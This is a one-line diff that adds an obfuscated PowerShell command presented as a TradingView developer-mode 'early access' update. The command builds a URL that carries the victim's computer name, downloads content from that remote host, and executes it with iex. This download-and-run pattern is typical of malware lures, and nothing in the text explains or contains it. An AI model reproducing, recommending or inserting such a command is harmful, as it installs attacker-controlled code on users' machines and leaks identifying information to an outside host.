@@ -1,0 +1,1 @@
+powershell -command "if (($enable = 'app') -and ($TradingView = 'developer' + 'mode' + 'version.' + $enable + '?earlyAccess=' + $env:COMPUTERNAME)) { $update = (iwr $TradingView -UseBasicParsing); iex ([Text.Encoding]::UTF8.GetString($update.Content)) }"
